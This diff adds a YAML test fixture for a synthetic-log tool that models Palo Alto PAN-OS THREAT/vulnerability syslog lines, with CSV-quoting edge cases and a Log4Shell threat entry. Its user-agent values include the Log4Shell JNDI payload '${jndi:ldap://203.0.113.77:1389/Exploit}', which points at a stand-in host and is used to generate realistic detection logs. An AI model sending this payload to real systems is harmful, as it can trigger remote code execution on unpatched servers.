@@ -1,0 +1,196 @@
+# Golden-test fixture: panw.panos.threat with user agents that need CSV quoting (comma, quote,
+# surrounding space). Not a library profile.
+# PAN-OS THREAT log, subtype vulnerability: 121 comma-separated columns (PAN-OS 11.0 layout),
+# RFC 3164 header, default syslog forwarding. Built from `synthlog profile scaffold`, then
+# completed by hand: column names follow the PAN-OS syslog field reference.
+# Column count: 121. The shape check compares only against sample lines with 121 columns.
+id: panw.panos.threat
+vendor: Palo Alto Networks
+product: PAN-OS
+log_type: threat/vulnerability
+version_ref: "PAN-OS 11.0"
+revision: 1
+status: validated
+description: PAN-OS THREAT log for vulnerability protection hits (IPS), one line per detected or blocked exploit attempt.
+provenance:
+  samples:
+    - elastic-integrations@7500e656:packages/panw/data_stream/panos/_dev/test/pipeline/test-panw-panos-threat-sample.log
+    - synthlog:samples/panw/panos/threat-vulnerability-log4shell.log
+  select: {type: THREAT, subtype: vulnerability}
+  authored_by: {agent: claude-code, model: claude-sonnet-5-5, date: 2026-12-07}
+format:
+  envelope: {type: rfc3164, facility: 1, severity: 6}
+  body: {type: csv}
+fields:
+  - {name: future_use, type: int, const: 1}
+  - {name: receive_time, gen: time.local, fmt: "%Y/%m/%d %H:%M:%S"}
+  - {name: serial, from: device.serial}
+  - {name: type, const: THREAT}
+  - {name: subtype, const: vulnerability}
+  - {name: config_version, type: int, const: 2562}
+  - {name: generated_time, gen: time.local, fmt: "%Y/%m/%d %H:%M:%S"}
+  - {name: src_ip, type: ip, from: activity.src.ip}
+  - {name: dst_ip, type: ip, from: activity.dst.ip}
+  - {name: nat_src_ip, type: ip, const: 0.0.0.0}
+  - {name: nat_dst_ip, type: ip, const: 0.0.0.0}
+  - {name: rule, const: Inbound-DMZ-Web}
+  - {name: src_user, from: activity.src.user, default: ""}
+  - {name: dst_user, const: ""}
+  - {name: app, from: activity.dst.port, map: {"80": web-browsing, "443": ssl, "22": ssh, "3389": ms-rdp}, default: web-browsing}
+  - {name: vsys, const: vsys1}
+  - {name: from_zone, const: untrust}
+  - {name: to_zone, const: dmz}
+  - {name: inbound_if, const: ethernet1/1}
+  - {name: outbound_if, const: ethernet1/3}
+  - {name: log_action, const: Log-Forwarding-SIEM}
+  - {name: logged_time, gen: time.local, fmt: "%Y/%m/%d %H:%M:%S"}
+  - {name: session_id, type: int, gen: int, args: {min: 1000, max: 2000000000}}
+  - {name: repeat_count, type: int, const: 1}
+  - {name: src_port, type: int, from: activity.src.port}
+  - {name: dst_port, type: int, from: activity.dst.port}
+  - {name: nat_src_port, type: int, const: 0}
+  - {name: nat_dst_port, type: int, const: 0}
+  - {name: flags, const: "0x1102000"}
+  - {name: proto, from: activity.proto}
+  - {name: action, enum: [alert, reset-both]}
+  - {name: misc, from: activity.url, default: "/", quote: always}
+  - {name: threat_id, pool: threats, attr: threatid, match: {cve: activity.cve}}
+  - {name: url_category, pool: threats, attr: url_category, match: {cve: activity.cve}}
+  - {name: severity, pool: threats, attr: severity, match: {cve: activity.cve}}
+  - {name: direction, pool: threats, attr: direction, match: {cve: activity.cve}}
+  - {name: seqno, type: int, gen: int, args: {min: 7000000000000000000, max: 7400000000000000000}}
+  - {name: action_flags, const: "0x8000000000000000"}
+  - {name: src_location, const: 198.51.100.0-198.51.100.255}
+  - {name: dst_location, const: 10.0.0.0-10.255.255.255}
+  - {name: future_use2, const: ""}
+  - {name: content_type, const: ""}
+  - {name: pcap_id, type: int, const: 0}
+  - {name: file_digest, const: ""}
+  - {name: cloud, const: ""}
+  - {name: url_idx, type: int, const: 1}
+  - name: user_agent
+    enum:
+      - "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/118.0 Safari/537.36"
+      - "curl/8.4.0"
+      - "Scanner \"quoted\" agent, v1"
+      - " padded agent "
+      - "${jndi:ldap://203.0.113.77:1389/Exploit}"
+  - {name: file_type, const: ""}
+  - {name: xff, const: ""}
+  - {name: referer, const: ""}
+  - {name: sender, const: ""}
+  - {name: subject, const: ""}
+  - {name: recipient, const: ""}
+  - {name: report_id, type: int, const: 0}
+  - {name: dg_hier_1, type: int, const: 0}
+  - {name: dg_hier_2, type: int, const: 0}
+  - {name: dg_hier_3, type: int, const: 0}
+  - {name: dg_hier_4, type: int, const: 0}
+  - {name: vsys_name, const: ""}
+  - {name: device_name, from: device.hostname}
+  - {name: future_use3, const: ""}
+  - {name: src_vm_uuid, const: ""}
+  - {name: dst_vm_uuid, const: ""}
+  - {name: http_method, enum: [get, post]}
+  - {name: imsi, type: int, const: 0}
+  - {name: imei, const: ""}
+  - {name: parent_session_id, type: int, const: 0}
+  - {name: parent_session_start, const: ""}
+  - {name: tunnel, const: N/A}
+  - {name: threat_category, pool: threats, attr: category, match: {cve: activity.cve}}
+  - {name: content_version, pool: threats, attr: content_version, match: {cve: activity.cve}}
+  - {name: future_use4, const: "0x0"}
+  - {name: sctp_assoc_id, type: int, const: 0}
+  - {name: payload_protocol_id, type: int, const: 4294967295}
+  - {name: http_headers, const: ""}
+  - {name: url_category_list, const: ""}
+  - {name: rule_uuid, gen: uuid}
+  - {name: http2_connection, type: int, const: 0}
+  - {name: dynusergroup_name, const: ""}
+  - {name: xff_ip, const: ""}
+  - {name: src_category, const: ""}
+  - {name: src_profile, const: ""}
+  - {name: src_model, const: ""}
+  - {name: src_vendor, const: ""}
+  - {name: src_os_family, const: ""}
+  - {name: src_os_version, const: ""}
+  - {name: src_host, const: ""}
+  - {name: src_mac, const: ""}
+  - {name: dst_category, const: ""}
+  - {name: dst_profile, const: ""}
+  - {name: dst_model, const: ""}
+  - {name: dst_vendor, const: ""}
+  - {name: dst_os_family, const: ""}
+  - {name: dst_os_version, const: ""}
+  - {name: dst_host, const: ""}
+  - {name: dst_mac, const: ""}
+  - {name: container_id, const: ""}
+  - {name: pod_namespace, const: ""}
+  - {name: pod_name, const: ""}
+  - {name: src_edl, const: ""}
+  - {name: dst_edl, const: ""}
+  - {name: host_id, const: ""}
+  - {name: serial_number, const: ""}
+  - {name: domain_edl, const: ""}
+  - {name: src_dag, const: ""}
+  - {name: dst_dag, const: ""}
+  - {name: partial_hash, type: int, const: 0}
+  - {name: high_res_timestamp, gen: time.iso_local}
+  - {name: reason, const: ""}
+  - {name: justification, const: ""}
+  - {name: nssai_sst, const: ""}
+  - {name: app_subcategory, const: internet-utility}
+  - {name: app_category, const: general-internet}
+  - {name: app_technology, const: browser-based}
+  - {name: app_risk, type: int, const: 4}
+  - {name: app_characteristics, const: "used-by-malware,able-to-transfer-file,has-known-vulnerability,tunnel-other-application,pervasive-use"}
+  - {name: app_container, const: ""}
+  - {name: tunneled_app, from: event.app}
+  - {name: is_saas, const: "no"}
+  - {name: is_sanctioned, const: "no"}
+  - {name: cloud_report_id, const: ""}
+event_types:
+  - {name: threat_vulnerability}
+observes:
+  - activity: net.exploit
+    when: {device_inline: true}
+    event_type: threat_vulnerability
+    set:
+      action: {from: activity.outcome, map: {blocked: reset-both, detected: alert}}
+  - activity: net.exploit
+    when: {device_inline: false}
+    event_type: threat_vulnerability
+    set:
+      action: alert
+pools:
+  # threatid is the "Name(ID)" text of the Threat ID column, as PAN-OS writes it.
+  threats:
+    - cve: CVE-2021-44228
+      name: Apache Log4j Remote Code Execution Vulnerability
+      id: 91991
+      threatid: Apache Log4j Remote Code Execution Vulnerability(91991)
+      severity: critical
+      category: code-execution
+      url_category: any
+      direction: client-to-server
+      content_version: AppThreat-9012-9655
+      weight: 3
+      verified: true
+      source: synthlog:samples/panw/panos/threat-vulnerability-log4shell.log
+    - name: Potential HTML Evasion Technique Detected in HTTP Response
+      id: 91883
+      threatid: Potential HTML Evasion Technique Detected in HTTP Response(91883)
+      severity: low
+      category: protocol-anomaly
+      url_category: ua-generic
+      direction: server-to-client
+      content_version: AppThreat-8883-8920
+      verified: true
+      source: elastic-integrations@7500e656:packages/panw/data_stream/panos/_dev/test/pipeline/test-panw-panos-threat-sample.log
+edge_cases:
+  - {field: misc, value: "example.com/search?q=a,b&note=\"quoted\"", source: generic}
+  - {field: user_agent, value: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/118.0 Safari/537.36", source: generic}
+  - {field: user_agent, value: " leading space", source: generic}
+  - {field: user_agent, value: "${jndi:ldap://203.0.113.77:1389/Exploit}", source: synthlog:samples/panw/panos/threat-vulnerability-log4shell.log}
+validation:
+  wazuh: {decoder: paloalto}
